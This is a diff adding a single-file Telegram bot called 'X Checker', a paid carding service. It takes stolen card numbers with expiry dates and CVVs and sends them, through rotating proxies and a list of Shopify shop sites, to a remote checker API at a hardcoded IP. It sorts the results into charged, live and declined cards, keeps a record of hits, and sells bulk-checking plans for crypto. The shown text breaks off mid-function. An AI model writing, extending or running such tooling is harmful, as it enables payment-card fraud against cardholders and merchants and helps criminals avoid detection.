@@ -1,0 +1,1865 @@
+# ══════════════════════════════════════════════════════════════════════════════
+#  ✧ 𝗫 𝗖𝗛𝗘𝗖𝗞𝗘𝗥 ✧ · Single-File Bot (aiogram 3) · Dev: @Senselessme
+#  API: http://103.83.87.12:8081/check?cc={cc}&site={site}&proxy={proxy}
+# ══════════════════════════════════════════════════════════════════════════════
+
+import asyncio, gzip, html, json, logging, os, random, re, sqlite3, string, sys, threading, time, urllib.parse
+from contextlib import contextmanager
+from datetime import datetime, timezone, timedelta
+from typing import Any, Dict, List, Optional
+
+import aiohttp
+from aiohttp import web
+from aiogram import Bot, Dispatcher, F, Router
+from aiogram.client.default import DefaultBotProperties
+from aiogram.enums import ParseMode
+from aiogram.filters import Command, CommandStart
+from aiogram.types import (
+    Message, CallbackQuery, InlineKeyboardMarkup, InlineKeyboardButton,
+    BufferedInputFile, BotCommand,
+)
+from aiogram.exceptions import TelegramBadRequest
+
+# ── CONFIG ───────────────────────────────────────────────────────────────────
+BOT_TOKEN      = os.getenv("BOT_TOKEN", "")
+DB_PATH        = os.getenv("DB_PATH", "xchecker.db")
+BACKUP_DIR     = os.getenv("BACKUP_DIR", "backups")
+OWNER_ID       = int(os.getenv("OWNER_ID", "8702055342"))
+OWNER_USERNAME = os.getenv("OWNER_USERNAME", "Senselessme")
+OWNER_NAME     = os.getenv("OWNER_NAME", "Noval")
+DEV_LINK       = f"https://t.me/{OWNER_USERNAME}"
+DEV_TAG        = f"<a href='{DEV_LINK}'><b>@{OWNER_USERNAME}</b></a>"
+
+DEFAULT_ADMIN_IDS = [8919487892]
+
+API_BASE = os.getenv("API_BASE", "http://103.83.87.12:8081/check")
+
+VIDEOS = [
+    "https://files.catbox.moe/rpitny.mp4",
+    "https://files.catbox.moe/g3v4vq.mp4",
+    "https://files.catbox.moe/wupvkq.mp4",
+    "https://files.catbox.moe/sd3b6a.mp4",
+    "https://files.catbox.moe/b7j371.mp4",
+    "https://files.catbox.moe/oocuhl.mp4",
+    "https://files.catbox.moe/jzkofh.mp4",
+    "https://files.catbox.moe/r72z6m.mp4",
+    "https://files.catbox.moe/4s3c6q.mp4",
+]
+
+CHECK_TIMEOUT      = 45
+CONNECT_TIMEOUT    = 10
+SOCK_READ_TIMEOUT  = 30
+CARD_COOLDOWN_SEC  = 1.5
+MASS_CONCURRENCY   = 6
+MASS_EDIT_INTERVAL = 1.2
+
+DEFAULT_PLANS = {
+    "free":   {"name": "FREE",    "limit": 5000,   "batch": 1000,  "price_usd": 0,  "days": 0},
+    "prem":   {"name": "PREMIUM", "limit": 20000,  "batch": 5000,  "price_usd": 3,  "days": 30},
+    "max":    {"name": "MAX",     "limit": 50000,  "batch": 10000, "price_usd": 7,  "days": 30},
+    "unl":    {"name": "MAX UNL", "limit": 100000, "batch": 20000, "price_usd": 10, "days": 30},
+}
+
+# ── EMOJI ────────────────────────────────────────────────────────────────────
+EMOJI = {
+    "approve1": "5796688927280602292", "approve2": "5828139585514773633",
+    "approve3": "5827729076835589339", "decline1": "5825852468185014604",
+    "decline2": "5931491191739653399", "error1":   "5828029149020691928",
+    "error2":   "5798903567037244033", "error3":   "5796628763378720312",
+    "error4":   "5827974461202111981", "error5":   "5827757805871834229",
+    "error6":   "5796506339630914701",
+    "meme1": "5445359391287043368", "meme2": "6129399728506412489",
+    "meme3": "6129812371784342357", "meme4": "6132184924603554220",
+    "meme5": "6129863473305230077", "meme6": "6136389070521114052",
+    "meme7": "6129911435205024348", "meme8": "6129795982189141421",
+    "meme9": "6129786503196319136", "meme10":"5425080428321088028",
+    "meme11":"5237829955978547322", "meme12":"5237691237124820624",
+    "meme13":"5355294343701747258", "meme14":"5238168687164279948",
+    "send": "5902016123972358349", "check": "5893365724830765382",
+    "cross": "5895652322469482989", "ban": "5895514131896733546",
+    "at": "5893163582194978381", "music": "5893081007153746175",
+    "plane": "5893100690988863311", "bell": "5892966078123872045",
+    "phone": "5893333516871012690", "clock": "5895713431264170680",
+    "zzz": "5893297890117292323", "star": "5893102202817352158",
+    "search": "5893281616486209299", "flash": "5893321843149902412",
+    "bolt": "5893382531037794941", "snow": "5893203503915996356",
+    "heart": "5893450623449305489", "plus": "5893193062850499428",
+    "rocket": "5893162100431261050", "warn": "5893401729541608160",
+    "hand": "5902453596456227896", "dot": "6041705726206808304",
+    "cube": "5904692292324692386", "circle": "5904238507555033712",
+    "cone": "5893431652578758294", "pin": "5470016867252855402",
+    "tag": "5258332798409783582", "diamond": "5404558404565875143",
+    "shield": "5388774339623540025", "crown": "5260249805522744465",
+    "gem": "5303242028723753471", "fire": "5390997973041701983",
+    "drop": "5257952710983955418", "box": "5402104393396931859",
+    "card": "5240147597640876449", "wallet": "5197252827247841976",
+    "bank": "5240428351063081133", "globe": "5246734896356936944",
+    "lock": "5794265835581219427", "unlock": "5794370297775791437",
+    "key": "5796157163084718357", "user": "5796688927280602292",
+    # extra aliases
+    "loading": "5895713431264170680", "smile":   "5893450623449305489",
+    "online":  "5904238507555033712", "chat":    "5902016123972358349",
+}
+
+def pe(name: str) -> str:
+    eid = EMOJI.get(name, EMOJI["diamond"])
+    return f'<tg-emoji emoji-id="{eid}">✨</tg-emoji>'
+
+def pbtn(text: str, *, icon="diamond", color="primary", callback_data=None, url=None):
+    kw: Dict[str, Any] = {"text": text}
+    if callback_data: kw["callback_data"] = callback_data
+    if url: kw["url"] = url
+    try:
+        if color in ("primary", "success", "danger"):
+            kw["style"] = color
+        kw["icon_custom_emoji_id"] = EMOJI.get(icon, EMOJI["diamond"])
+        return InlineKeyboardButton(**kw)
+    except TypeError:
+        kw.pop("style", None)
+        kw.pop("icon_custom_emoji_id", None)
+        return InlineKeyboardButton(**kw)
+
+logging.basicConfig(level=logging.INFO, format="%(asctime)s | %(levelname)s | %(message)s", stream=sys.stderr)
+log = logging.getLogger("xchecker")
+
+# ── DB SETUP ─────────────────────────────────────────────────────────────────
+_conn: Optional[sqlite3.Connection] = None
+_lock = threading.RLock()
+
+def _get_conn() -> sqlite3.Connection:
+    global _conn
+    if _conn is None:
+        os.makedirs(os.path.dirname(DB_PATH) or ".", exist_ok=True)
+        _conn = sqlite3.connect(DB_PATH, timeout=60, check_same_thread=False)
+        _conn.row_factory = sqlite3.Row
+        _conn.execute("PRAGMA journal_mode=WAL")
+        _conn.execute("PRAGMA busy_timeout=60000")
+    return _conn
+
+@contextmanager
+def db():
+    c = _get_conn()
+    with _lock:
+        try:
+            yield c; c.commit()
+        except Exception:
+            c.rollback(); raise
+
+def init_db():
+    os.makedirs(BACKUP_DIR, exist_ok=True)
+    with db() as c:
+        c.executescript("""
+        CREATE TABLE IF NOT EXISTS settings (key TEXT PRIMARY KEY, value TEXT);
+        CREATE TABLE IF NOT EXISTS users (
+            uid INTEGER PRIMARY KEY, username TEXT DEFAULT '', full_name TEXT DEFAULT '',
+            plan TEXT DEFAULT 'free', credits INTEGER DEFAULT 0, daily_checks INTEGER DEFAULT 0,
+            last_check_date TEXT DEFAULT '', total_checks INTEGER DEFAULT 0,
+            total_hits INTEGER DEFAULT 0, banned INTEGER DEFAULT 0,
+            ban_reason TEXT DEFAULT '', expires_at TEXT DEFAULT '',
+            joined_at TEXT DEFAULT '', last_seen TEXT DEFAULT ''
+        );
+        CREATE TABLE IF NOT EXISTS proxies (
+            id INTEGER PRIMARY KEY AUTOINCREMENT,
+            owner_uid INTEGER DEFAULT 0, proxy TEXT, status TEXT DEFAULT 'unknown',
+            latency REAL DEFAULT 0, checked_at TEXT DEFAULT '',
+            UNIQUE(owner_uid, proxy)
+        );
+        CREATE TABLE IF NOT EXISTS sites (
+            id INTEGER PRIMARY KEY AUTOINCREMENT,
+            url TEXT UNIQUE, status TEXT DEFAULT 'unknown', added_by INTEGER, ts TEXT
+        );
+        CREATE TABLE IF NOT EXISTS force_channels (
+            id INTEGER PRIMARY KEY AUTOINCREMENT,
+            chat_id TEXT UNIQUE, title TEXT DEFAULT '',
+            invite_link TEXT DEFAULT '', enabled INTEGER DEFAULT 1
+        );
+        CREATE TABLE IF NOT EXISTS logs (
+            id INTEGER PRIMARY KEY AUTOINCREMENT, uid INTEGER, cc TEXT,
+            cls TEXT, response TEXT, amount REAL, currency TEXT,
+            gateway TEXT, site TEXT, ts TEXT
+        );
+        CREATE TABLE IF NOT EXISTS keys (
+            code TEXT PRIMARY KEY, plan TEXT, days INTEGER DEFAULT 30,
+            max_uses INTEGER DEFAULT 1, used INTEGER DEFAULT 0, created_at TEXT DEFAULT ''
+        );
+        CREATE TABLE IF NOT EXISTS admins (uid INTEGER PRIMARY KEY, added_by INTEGER, ts TEXT);
+        CREATE TABLE IF NOT EXISTS owners (uid INTEGER PRIMARY KEY, added_by INTEGER, ts TEXT);
+        CREATE TABLE IF NOT EXISTS saved_cards (
+            uid INTEGER, cc TEXT, ts TEXT, PRIMARY KEY (uid, cc)
+        );
+        """)
+        for k, v in [
+            ("maintenance", "0"),
+            ("notify_channel", ""),
+            ("hit_log_channel", ""),
+            ("feedback_group", ""),
+            ("worker_url", API_BASE),
+            ("worker_key", ""),
+            ("plans", json.dumps(DEFAULT_PLANS)),
+            ("bot_locked", "0"),
+        ]:
+            c.execute("INSERT OR IGNORE INTO settings(key,value) VALUES (?,?)", (k, v))
+        now = datetime.now(timezone.utc).isoformat()
+        for aid in DEFAULT_ADMIN_IDS:
+            c.execute("INSERT OR IGNORE INTO admins(uid, added_by, ts) VALUES (?,?,?)",
+                      (aid, OWNER_ID, now))
+
+def get_setting(k, default=""):
+    with db() as c:
+        r = c.execute("SELECT value FROM settings WHERE key=?", (k,)).fetchone()
+        return r["value"] if r else default
+
+def set_setting(k, v):
+    with db() as c:
+        c.execute("INSERT INTO settings(key,value) VALUES (?,?) ON CONFLICT(key) DO UPDATE SET value=excluded.value",
+                  (k, str(v)))
+
+def get_plans():
+    try: return json.loads(get_setting("plans", "{}")) or json.loads(json.dumps(DEFAULT_PLANS))
+    except: return json.loads(json.dumps(DEFAULT_PLANS))
+
+def ensure_user(uid, username="", full_name=""):
+    now = datetime.now(timezone.utc).isoformat()
+    today = datetime.now(timezone.utc).date().isoformat()
+    with db() as c:
+        c.execute("INSERT OR IGNORE INTO users(uid,username,full_name,joined_at,last_seen) VALUES (?,?,?,?,?)",
+                  (uid, username or "", full_name or "", today, now))
+        c.execute("UPDATE users SET username=?, full_name=?, last_seen=? WHERE uid=?",
+                  (username or "", full_name or "", now, uid))
+
+def get_user(uid):
+    with db() as c: return c.execute("SELECT * FROM users WHERE uid=?", (uid,)).fetchone()
+
+def is_owner(uid):
+    if uid == OWNER_ID:
+        return True
+    with db() as c:
+        return bool(c.execute("SELECT 1 FROM owners WHERE uid=?", (uid,)).fetchone())
+
+def is_admin(uid):
+    if is_owner(uid) or uid in DEFAULT_ADMIN_IDS:
+        return True
+    with db() as c:
+        return bool(c.execute("SELECT 1 FROM admins WHERE uid=?", (uid,)).fetchone())
+
+def effective_plan(uid):
+    u = get_user(uid)
+    if not u: return "free"
+    plans = get_plans()
+    plan = u["plan"] if u["plan"] in plans else "free"
+    if plan != "free" and u["expires_at"]:
+        try:
+            if datetime.now(timezone.utc) > datetime.fromisoformat(u["expires_at"]):
+                with db() as c: c.execute("UPDATE users SET plan='free', expires_at='' WHERE uid=?", (uid,))
+                return "free"
+        except: pass
+    return plan
+
+def consume_quota(uid, amount=1):
+    if is_admin(uid): return True, "admin"
+    ensure_user(uid)
+    u = get_user(uid)
+    if not u or u["banned"]: return False, "banned"
+    plan_key = effective_plan(uid); plans = get_plans()
+    p = plans.get(plan_key, plans["free"])
+    today = datetime.now(timezone.utc).date().isoformat()
+    if u["last_check_date"] != today:
+        with db() as c: c.execute("UPDATE users SET daily_checks=0, last_check_date=? WHERE uid=?", (today, uid))
+        u = get_user(uid)
+    if u["daily_checks"] + amount <= p["limit"]:
+        with db() as c:
+            c.execute("UPDATE users SET daily_checks=daily_checks+?, total_checks=total_checks+? WHERE uid=?",
+                      (amount, amount, uid))
+        return True, plan_key
+    return False, "limit"
+
+# ── HTTP & UTILS ─────────────────────────────────────────────────────────────
+_http: Optional[aiohttp.ClientSession] = None
+
+def http():
+    global _http
+    if _http is None or _http.closed:
+        _http = aiohttp.ClientSession(
+            connector=aiohttp.TCPConnector(limit=200, ttl_dns_cache=300, ssl=False),
+            timeout=aiohttp.ClientTimeout(total=CHECK_TIMEOUT, connect=CONNECT_TIMEOUT, sock_read=SOCK_READ_TIMEOUT))
+    return _http
+
+def esc(s): return html.escape(str(s) if s is not None else "")
+CC_RE = re.compile(r"^\d{13,19}\|\d{1,2}\|\d{2,4}\|\d{3,4}$")
+
+def normalize_cc(raw):
+    if not raw: return None
+    s = re.sub(r"[\s:;,/\-]+", "|", str(raw).strip())
+    parts = [p for p in s.split("|") if p]
+    if len(parts) != 4: return None
+    num, mm, yy, cvv = (re.sub(r"\D", "", x) for x in parts)
+    if not (num and mm and yy and cvv) or not (13 <= len(num) <= 19): return None
+    if len(yy) == 4: yy = yy[2:]
+    if len(cvv) < 3: cvv = cvv.zfill(3)
+    cc = f"{num}|{mm.zfill(2)[:2]}|{yy.zfill(2)[:2]}|{cvv[:4]}"
+    return cc if CC_RE.match(cc) else None
+
+def parse_cards(raw):
+    out, seen = [], set()
+    for tok in re.split(r"[\s,;]+", raw or ""):
+        n = normalize_cc(tok)
+        if n and n not in seen: seen.add(n); out.append(n)
+    return out
+
+def card_brand(num):
+    if num.startswith("4"): return "VISA"
+    if num.startswith(("51","52","53","54","55")) or re.match(r"^222[1-9]|^22[3-9]|^2[3-6]|^27[0-1]", num): return "MASTERCARD"
+    if num.startswith(("34","37")): return "AMEX"
+    if num.startswith(("6011","65")): return "DISCOVER"
+    if num.startswith(("506","507","650")): return "ELO"
+    if num.startswith("35"): return "JCB"
+    return "UNKNOWN"
+
+def norm_proxy(line):
+    if not line: return None
+    p = str(line).strip()
+    if not p or p.startswith("#"): return None
+    scheme = "http"
+    for s in ("socks5://", "socks4://", "http://", "https://"):
+        if p.startswith(s): scheme = s[:-3]; p = p[len(s):]
+    parts = p.split(":")
+    if len(parts) == 4: return f"{scheme}://{parts[2]}:{parts[3]}@{parts[0]}:{parts[1]}"
+    if len(parts) == 2: return f"{scheme}://{parts[0]}:{parts[1]}"
+    if "@" in p: return f"{scheme}://{p}"
+    return None
+
+def parse_proxies(raw):
+    out, seen = [], set()
+    for t in re.split(r"[\r\n,;\t]+", raw or ""):
+        n = norm_proxy(t)
+        if n and n not in seen: seen.add(n); out.append(n)
+    return out
+
+def country_flag(code):
+    if not code or len(code) != 2 or not code.isalpha(): return "🌍"
+    return chr(0x1F1E6 + ord(code[0].upper()) - 65) + chr(0x1F1E6 + ord(code[1].upper()) - 65)
+
+async def lookup_bin(bin6):
+    bin6 = re.sub(r"\D", "", bin6 or "")[:6]
+    if len(bin6) < 6: return {"error": "invalid bin"}
+    try:
+        async with http().get(f"https://lookup.binlist.net/{bin6}",
+                              headers={"Accept-Version": "3"},
+                              timeout=aiohttp.ClientTimeout(total=6)) as r:
+            if r.status == 200:
+                d = await r.json()
+                return {
+                    "bin": bin6, "brand": str(d.get("scheme") or "N/A").upper(),
+                    "level": str(d.get("brand") or "N/A"), "type": str(d.get("type") or "N/A").upper(),
+                    "bank": str((d.get("bank") or {}).get("name") or "N/A"),
+                    "country": str((d.get("country") or {}).get("name") or "N/A"),
+                    "country_code": str((d.get("country") or {}).get("alpha2") or ""),
+                    "flag": country_flag((d.get("country") or {}).get("alpha2") or ""),
+                }
+    except: pass
+    return {"error": "BIN not found"}
+
+# ── PROXY / SITE MANAGEMENT ──────────────────────────────────────────────────
+_rot_p, _rot_s = {}, {}
+
+def add_proxies(owner_uid, plist):
+    n = 0
+    with db() as c:
+        for p in plist:
+            n += c.execute("INSERT OR IGNORE INTO proxies(owner_uid,proxy) VALUES (?,?)", (owner_uid, p)).rowcount
+    return n
+
+def get_live_proxies(owner_uid):
+    with db() as c:
+        return [r["proxy"] for r in c.execute(
+            "SELECT proxy FROM proxies WHERE owner_uid=? AND status='live' ORDER BY latency",
+            (owner_uid,)).fetchall()]
+
+def rotate_proxy(uid, plist):
+    if not plist: return None
+    i = _rot_p.get(uid, 0); _rot_p[uid] = i + 1
+    return plist[i % len(plist)]
+
+def add_site(url, added_by=0):
+    u = url.strip().lower()
+    for p in ("https://", "http://"):
+        if u.startswith(p): u = u[len(p):]
+    u = u.split("/")[0].strip()
+    if not u or "." not in u: return False
+    with db() as c:
+        c.execute("INSERT OR IGNORE INTO sites(url, status, added_by, ts) VALUES (?, 'live', ?, ?)",
+                  (u, added_by, datetime.now(timezone.utc).isoformat()))
+    return True
+
+def del_site(url: str) -> bool:
+    u = url.strip().lower()
+    for p in ("https://", "http://"):
+        if u.startswith(p): u = u[len(p):]
+    u = u.split("/")[0].strip()
+    with db() as c:
+        return c.execute("DELETE FROM sites WHERE url=?", (u,)).rowcount > 0
+
+def get_sites():
+    with db() as c:
+        return [r["url"] for r in c.execute("SELECT url FROM sites WHERE status='live' ORDER BY id").fetchall()]
+
+def rotate_site(uid):
+    sites = get_sites()
+    if not sites: return None
+    i = _rot_s.get(uid, 0); _rot_s[uid] = i + 1
+    return sites[i % len(sites)]
+
+async def check_proxy_live(proxy):
+    t0 = time.time()
+    try:
+        async with http().get("https://api.ipify.org", proxy=proxy,
+                              timeout=aiohttp.ClientTimeout(total=8)) as r:
+            if r.status == 200:
+                txt = await r.text(errors="ignore")
+                if any(c.isdigit() for c in txt): return True, round(time.time() - t0, 2)
+    except: pass
+    return False, 0.0
+
+async def check_site_live(url: str) -> bool:
+    try:
+        async with http().get(f"https://{url}", timeout=aiohttp.ClientTimeout(total=8)) as r:
+            return r.status < 500
+    except Exception:
+        return False
+
+async def validate_and_save_proxies(uid, proxies):
+    live, dead = [], []
+    latencies: Dict[str, float] = {}
+    sem = asyncio.Semaphore(10)
+    async def one(p):
+        async with sem:
+            ok, lat = await check_proxy_live(p)
+            if ok: live.append(p); latencies[p] = lat
+            else: dead.append(p)
+    await asyncio.gather(*(one(p) for p in proxies))
+    add_proxies(uid, live)
+    with db() as c:
+        for p in live:
+            c.execute("UPDATE proxies SET status='live', latency=?, checked_at=? WHERE owner_uid=? AND proxy=?",
+                      (latencies.get(p, 0.0), datetime.now(timezone.utc).isoformat(), uid, p))
+    return live, dead
+
+# ── API CHECKER ──────────────────────────────────────────────────────────────
+def parse_api_response(data: Dict[str, Any]) -> Dict[str, Any]:
+    status    = str(data.get("Status", "")).upper()
+    charged   = str(data.get("Charged", "")).lower() == "true"
+    approved  = str(data.get("Approved", "")).lower() == "true"
+    amt_raw   = str(data.get("Amount", "0") or "0")
+    cur       = str(data.get("Currency", "USD") or "USD")
+    gateway   = str(data.get("Gateway", "Shopify") or "Shopify")
+    time_s    = str(data.get("Time", "0") or "0").replace("s", "").replace("~ $", "").strip()
+    try: amt = float(re.sub(r"[^\d.]", "", amt_raw) or "0")
+    except: amt = 0.0
+
+    msg = status or str(data.get("Message", "") or data.get("Response", "") or "")
+    up = msg.upper()
+
+    if charged or "ORDER_PLACED" in up or "CHARGED" in up or "PAID" in up:
+        cls = "charged"
+    elif "INSUFFICIENT" in up or "NSF" in up:
+        cls = "approved_nsf"
+    elif "INCORRECT_CVC" in up or "CVC" in up or "CVV" in up:
+        cls = "approved_ccn"
+    elif "3DS" in up or "3D_SECURE" in up or "OTP_REQUIRED" in up:
+        cls = "approved_3ds"
+    elif approved:
+        cls = "approved"
+    elif "PROXY" in up or "TIMEOUT" in up or "CANNOT CONNECT" in up or "I/O" in up:
+        cls = "proxy_error"
+    elif "NO_PRODUCT" in up or "SITE" in up or "404" in up:
+        cls = "site_error"
+    elif "RATE" in up or "LIMIT" in up:
+        cls = "rate_limited"
+    elif "DECLINED" in up or "DECLINE" in up or "DO_NOT_HONOR" in up or "FRAUD" in up:
+        cls = "declined"
+    else:
+        cls = "declined"
+
+    if not msg: msg = "CARD_DECLINED"
+    return {"cls": cls, "response": msg[:200], "amount": amt, "currency": cur,
+            "gateway": gateway, "time_taken": time_s, "raw": data}
+
+async def call_checker(cc: str, proxy: str, uid: int, retries: int = 2) -> Dict[str, Any]:
+    base = get_setting("worker_url", API_BASE)
+    site = rotate_site(uid)
+    if not site:
+        return {"cls": "site_error", "response": "NO_SITE_CONFIGURED", "amount": 0.0,
+                "currency": "USD", "gateway": "Shopify", "_proxy": proxy, "_time": 0.0, "_site": ""}
+    params = {"cc": cc, "site": site, "proxy": proxy or ""}
+    url = base + "?" + urllib.parse.urlencode(params, safe="|")
+    t0 = time.time()
+    for attempt in range(retries):
+        try:
+            async with http().get(url) as r:
+                text = await r.text(errors="ignore")
+                try: data = json.loads(text)
+                except: data = {"Status": "ERROR", "Message": text[:200]}
+                res = parse_api_response(data)
+                res["_proxy"] = proxy; res["_time"] = round(time.time() - t0, 2); res["_site"] = site
+                if res["cls"] in ("proxy_error", "site_error", "timeout") and attempt < retries - 1:
+                    await asyncio.sleep(1); continue
+                return res
+        except asyncio.TimeoutError:
+            if attempt < retries - 1: continue
+            return {"cls": "timeout", "response": "timeout", "amount": 0.0, "currency": "USD",
+                    "gateway": "Shopify", "_proxy": proxy, "_time": round(time.time() - t0, 2), "_site": site}
+        except Exception as e:
+            if attempt < retries - 1: continue
+            return {"cls": "error", "response": str(e)[:120], "amount": 0.0, "currency": "USD",
+                    "gateway": "Shopify", "_proxy": proxy, "_time": round(time.time() - t0, 2), "_site": site}
+    return {"cls": "error", "response": "retries exhausted", "amount": 0.0, "currency": "USD",
+            "gateway": "Shopify", "_proxy": proxy, "_time": round(time.time() - t0, 2), "_site": site}
+
+def is_hit(cls): return cls in ("charged", "approved", "approved_nsf", "approved_ccn", "approved_3ds")
+
+# ── UI & ANIMATION ───────────────────────────────────────────────────────────
+SPIN = ["◐", "◓", "◑", "◒"]
+
+def divider(): return "━━━━━━━━━━━━━━━━━━"
+def _bar(pct, w=14):
+    f = int(round(w * max(0, min(100, pct)) / 100))
+    return "[" + "▰" * f + "▱" * (w - f) + "]"
+
+def fmt_loading(cc, frame):
+    return f"{pe('loading')} <b>{frame} Checking...</b>\n<blockquote><code>{esc(cc)}</code></blockquote>"
+
+def fmt_start_frames(uid: int) -> List[str]:
+    u = get_user(uid); plan_key = effective_plan(uid); plans = get_plans()
+    p = plans.get(plan_key, plans["free"])
+    first_name = (u["full_name"] if u and u["full_name"] else (u["username"] if u else "User")) or "User"
+    plan_name = "ADMIN" if is_admin(uid) else p["name"]
+    usage = f"{u['daily_checks'] if u else 0}/{p['limit']}"
+    expiry = (u["expires_at"] if u and u["expires_at"] else "∞")
+    header = f"<b>✧ 𝗫 𝗖𝗛𝗘𝗖𝗞𝗘𝗥 ✧</b>\n\n"
+    f1 = f"{header}<b>Hey, {esc(first_name)} !</b> {pe('smile')}"
+    f2 = f"{f1}\n\n<b>Welcome to your premium workspace.</b>"
+    f3 = (f"{f2}\n\n<b>╭─ 𝗔𝗖𝗖𝗢𝗨𝗡𝗧 𝗜𝗡𝗙𝗢</b>\n<b>│</b>\n<b>├ 𝗨𝗦𝗘𝗥 𝗜𝗗  :</b> <code>{uid}</code>")
+    f4 = (f"{f3}\n<b>├ 𝗣𝗟𝗔𝗡     :</b> <b>{esc(plan_name)}</b>\n<b>├ 𝗨𝗦𝗔𝗚𝗘    :</b> <b>{esc(usage)}</b>\n<b>├ 𝗦𝗧𝗔𝗧𝗨𝗦   :</b> <b>ACTIVE</b> {pe('online')}")
+    f5 = f"{f4}\n<b>╰ 𝗘𝗫𝗣𝗜𝗥𝗬   :</b> <b>{esc(expiry)}</b>\n\n<b>⌁ 𝗫 𝗖𝗛𝗘𝗖𝗞𝗘𝗥  |  𝐃𝐞𝐯 {DEV_TAG}</b>"
+    return [f1, f2, f3, f4, f5]
+
+def fmt_single(cc: str, res: Dict[str, Any]) -> str:
+    cls = res.get("cls", "error")
+    is_h = is_hit(cls)
+    icon = pe("approve1") if cls == "charged" else (pe("approve2") if is_h else (pe("decline1") if cls == "declined" else pe("error1")))
+    num = cc.split("|")[0]; brand = card_brand(num)
+    masked = f"{num[:6]}{'*' * max(0, len(num) - 10)}{num[-4:]}" if len(num) > 10 else num
+    label = {"charged":"CHARGED", "approved":"LIVE", "approved_nsf":"LIVE · NSF", "approved_ccn":"LIVE · CCN",
+             "approved_3ds":"LIVE · 3DS", "declined":"DECLINED", "site_error":"SITE ERROR",
+             "proxy_error":"PROXY ERROR", "timeout":"TIMEOUT", "error":"ERROR", "rate_limited":"RATE LIMITED"}.get(cls, cls.upper())
+    amt = float(res.get("amount", 0) or 0); cur = res.get("currency", "USD")
+    resp = esc(str(res.get("response", ""))[:140]) or "unknown"
+    gate = esc(res.get("gateway", "Shopify"))
+    tt = str(res.get("time_taken", res.get("_time", 0))).replace("s", "").strip()
+    return (
+        f"{icon} <b>{label}</b>\n"
+        f"{divider()}\n"
+        f"{pe('diamond')} <b>BRAND</b> · <b>{esc(brand)}</b>\n"
+        f"{pe('card')} <b>CC</b> · <code>{esc(masked)}</code>\n"
+        f"{pe('check')} <b>Response</b> · <b>{resp}</b>\n"
+        f"{pe('gem')} <b>Amount</b> · <b>{amt:.2f} {esc(cur)}</b>\n"
+        f"{pe('bolt')} <b>Gate</b> · {gate}\n"
+        f"{pe('clock')} <b>Time</b> · {tt}s\n"
+        f"{divider()}\n"
+        f"{pe('user')} <b>DEV</b> · {DEV_TAG}"
+    )
+
+def fmt_progress(done: int, total: int, counts: Dict[str, int], elapsed: float) -> str:
+    pct = done * 100 / total if total else 0
+    live = counts.get("approved",0) + counts.get("approved_nsf",0) + counts.get("approved_ccn",0) + counts.get("approved_3ds",0)
+    err  = counts.get("error",0) + counts.get("timeout",0) + counts.get("proxy_error",0) + counts.get("site_error",0)
+    speed = done / elapsed if elapsed > 0 else 0
+    return (
+        f"{pe('loading')} <b>𝐗 𝐂𝐇𝐂𝐊𝐄𝐑 · MASS</b>\n"
+        f"<code>{done}/{total} · {pct:.0f}%</code>\n"
+        f"<code>{_bar(pct)}</code>\n\n"
+        f"{pe('approve1')} <b>HITS</b> {counts.get('charged',0) + live}   "
+        f"{pe('decline1')} <b>DECLINED</b> {counts.get('declined',0)}\n"
+        f"{pe('clock')} <b>TIMEOUT</b> {counts.get('timeout',0)}   "
+        f"{pe('error1')} <b>ERRORS</b> {err}\n\n"
+        f"{pe('bolt')} <b>SPEED</b> {speed:.1f} cc/s  ·  <b>TIME</b> {elapsed:.1f}s\n"
+        f"{divider()}\n"
+        f"{pe('user')} {DEV_TAG}"
+    )
+
+def fmt_summary(total, counts, elapsed, hits):
+    live = counts.get("approved",0) + counts.get("approved_nsf",0) + counts.get("approved_ccn",0) + counts.get("approved_3ds",0)
+    err  = counts.get("error",0) + counts.get("timeout",0) + counts.get("proxy_error",0) + counts.get("site_error",0)
+    return (
+        f"{pe('check')} <b>COMPLETE</b>\n"
+        f"{divider()}\n"
+        f"{pe('box')} <b>TOTAL</b> · {total}\n"
+        f"{pe('clock')} <b>TIME</b> · {elapsed:.1f}s\n"
+        f"{pe('approve1')} <b>CHARGED</b> · {counts.get('charged',0)}\n"
+        f"{pe('approve2')} <b>LIVE</b> · {live}\n"
+        f"{pe('decline1')} <b>DECLINED</b> · {counts.get('declined',0)}\n"
+        f"{pe('error1')} <b>ERRORS</b> · {err}\n"
+        f"{pe('gem')} <b>HITS</b> · {len(hits)}\n"
+        f"{divider()}\n"
+        f"{pe('user')} {DEV_TAG}"
+    )
+
+def fmt_profile(uid: int) -> str:
+    u = get_user(uid); plan_key = effective_plan(uid); plans = get_plans()
+    p = plans.get(plan_key, plans["free"])
+    uname = (u["username"] if u else "") or "N/A"
+    full_name = (u["full_name"] if u else "") or uname
+    expires = (u["expires_at"] if u else "") or "—"
+    daily = u["daily_checks"] if u else 0
+    return (
+        f"{pe('user')} <b>{esc(full_name)}</b> <code>#{uid}</code>\n"
+        f"{pe('tag')} <b>Handle</b> · @{esc(uname)}\n"
+        f"{pe('lock')} <b>Access</b> · <b>{esc('ADMIN' if is_admin(uid) else p['name'])}</b>\n"
+        f"{pe('clock')} <b>Expires</b> · {esc(expires)}\n"
+        f"{divider()}\n"
+        f"{pe('bolt')} <b>Daily</b> · {daily} / {p['limit']}\n"
+        f"{pe('gem')} <b>Credits</b> · {u['credits'] if u else 0}\n"
+        f"{divider()}\n"
+        f"{pe('user')} {DEV_TAG}"
+    )
+
+def fmt_plans() -> str:
+    plans = get_plans()
+    lines = [f"{pe('gem')} <b>Plans & Pricing</b>", divider()]
+    for key in ("free", "prem", "max", "unl"):
+        p = plans.get(key)
+        if not p: continue
+        lines.append(f"{pe('diamond')} <b>{esc(p['name'])}</b> · {p['limit']} cards · batch {p['batch']}" +
+                     (f" · ${p['price_usd']}" if p['price_usd'] else " · FREE"))
+    lines.append(divider())
+    lines.append(f"{pe('key')} <code>/redeem</code> KEY  ·  {pe('card')} /buy")
+    lines.append(f"{pe('user')} {DEV_TAG} · Crypto Only")
+    return "\n".join(lines)
+
+def fmt_hit_card(cc, res, bin_info, username):
+    cls = res.get("cls", "charged")
+    num = cc.split("|")[0]; brand = card_brand(num)
+    masked = f"{num[:6]}{'*' * max(0, len(num) - 10)}{num[-4:]}" if len(num) > 10 else num
+    resp_msg = esc(str(res.get("response", ""))[:160]) or "unknown"
+    amt = float(res.get("amount", 0) or 0); cur = res.get("currency", "USD")
+    gate = esc(res.get("gateway", "Shopify"))
+    tt = str(res.get("time_taken", res.get("_time", 0))).replace("s", "").strip()
+    bank = esc(bin_info.get("bank", "N/A")) if bin_info else "N/A"
+    country = esc(bin_info.get("country", "N/A")) if bin_info else "N/A"
+    flag = bin_info.get("flag", "🌍") if bin_info else "🌍"
